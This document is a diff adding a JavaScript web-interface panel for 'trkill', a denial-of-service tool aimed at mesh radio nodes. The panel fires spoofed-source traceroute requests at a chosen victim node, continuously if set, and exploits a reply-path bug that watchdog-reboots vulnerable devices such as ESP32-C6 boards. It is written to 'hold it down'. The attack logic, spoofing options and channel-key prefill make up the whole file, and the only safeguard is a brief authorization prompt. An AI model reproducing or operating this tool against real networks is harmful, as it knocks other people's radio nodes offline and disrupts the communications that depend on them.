@@ -1,0 +1,97 @@
+// trkill (Traceroute Crash) — web UI, co-located with its device code
+// (trkill.h/.cpp). A tool exports a panel descriptor { id, label, view };
+// app.js registers it as a tab. Fires the minimal traceroute request from an
+// unknown source at a victim; on vulnerable nodes (notably ESP32-C6) the reply
+// path wedges the CPU -> interrupt watchdog reboot. Repeat to hold it down.
+
+import { state, el } from "@nemanjan00/qrp";
+import { http } from "../../web/src/client.js";
+
+const api = http(""); // same-origin
+
+const tk = state({
+  target: "",   // victim node id (hex) — must be a real node
+  from: "",     // spoofed source (empty = fresh random unknown id per packet)
+  interval: 500,
+  count: 0,     // 0 = continuous
+  channel: 8,
+  key: "AQ==",
+  running: false,
+});
+
+// Channel/key registry for the picker — fetched from the device (same store the
+// Channels/Keys editors use), so picking a channel prefills its hash + key.
+const picker = state({ channels: [], keys: [] });
+function loadPicker() {
+  api.getChannels().then((c) => (picker.channels = c.channels || [])).catch(() => {});
+  api.getKeys().then((k) => (picker.keys = k.keys || [])).catch(() => {});
+}
+loadPicker();
+function pickChannel(idx) {
+  const c = picker.channels[idx];
+  if (!c) return; // "(custom)"
+  tk.channel = c.hash || 0;
+  const key = picker.keys.find((k) => k.id === c.key_id);
+  tk.key = key && key.psk && key.psk.length ? btoa(String.fromCharCode(...key.psk)) : "AQ==";
+}
+
+async function start() {
+  const target = (parseInt(tk.target.replace(/^!/, ""), 16) || 0) >>> 0;
+  if (!target) return; // no victim picked
+  if (!window.confirm("Crash this node?\nWatchdog-reboots the target (esp. ESP32-C6) for as long as it runs. Only on a mesh you are authorized to test.")) return;
+  const key = tk.key ? Uint8Array.from(atob(tk.key), (c) => c.charCodeAt(0)) : new Uint8Array(0);
+  await api.traceCrash({
+    target,
+    from: (parseInt(tk.from, 16) || 0) >>> 0,
+    channel: tk.channel | 0,
+    key,
+    count: tk.count | 0,
+    interval_ms: tk.interval | 0,
+  });
+  tk.running = true;
+}
+
+async function stop() {
+  await api.traceCrash({ stop: true });
+  tk.running = false;
+}
+
+function view() {
+  return el("div", { class: "blast" }, [
+    el("div", { class: "section-title" }, "TRACEROUTE CRASH"),
+    el("p", { class: "dim" }, "DoS via the traceroute reply bug — watchdog-reboots the victim (esp. ESP32-C6) while running"),
+    el("div", { class: "blast-row" }, [
+      el("span", { class: "keylbl" }, "target node hex"),
+      el("input", { class: "blast-in", placeholder: "!1234abcd", spellcheck: "false", bind: [tk, "target"] }),
+      el("span", { class: "keylbl" }, "from hex"),
+      el("input", { class: "blast-in sm", placeholder: "random", bind: [tk, "from"] }),
+    ]),
+    el("div", { class: "blast-row" }, [
+      el("span", { class: "keylbl" }, "interval ms"),
+      el("input", { class: "blast-in sm", bind: [tk, "interval"] }),
+      el("span", { class: "keylbl" }, "count (0=continuous)"),
+      el("input", { class: "blast-in sm", bind: [tk, "count"] }),
+    ]),
+    el("div", {}, () => el("div", { class: "blast-row" }, [
+      el("span", { class: "keylbl" }, "channel"),
+      el("select", { class: "blast-in", onchange: (e) => pickChannel(+e.target.value) }, [
+        el("option", { value: "-1" }, "(custom)"),
+        ...picker.channels.map((c, i) => el("option", { value: String(i) }, c.name || "(unnamed)")),
+      ]),
+      el("button", { class: "btn", onclick: loadPicker, title: "reload channels" }, "↻"),
+    ])),
+    el("div", { class: "blast-row" }, [
+      el("span", { class: "keylbl" }, "channel hash"),
+      el("input", { class: "blast-in sm", bind: [tk, "channel"] }),
+      el("span", { class: "keylbl" }, "key (base64)"),
+      el("input", { class: "blast-in", bind: [tk, "key"] }),
+    ]),
+    el("div", { class: "blast-row" }, [
+      el("button", { class: () => "btn go" + (tk.running ? " on" : ""), onclick: start }, "start"),
+      el("button", { class: "btn", onclick: stop }, "stop"),
+      el("span", { class: () => "blast-stat" + (tk.running ? " on" : "") }, () => (tk.running ? "● crashing" : "idle")),
+    ]),
+  ]);
+}
+
+export default { id: "trkill", label: "tr-crash", view };
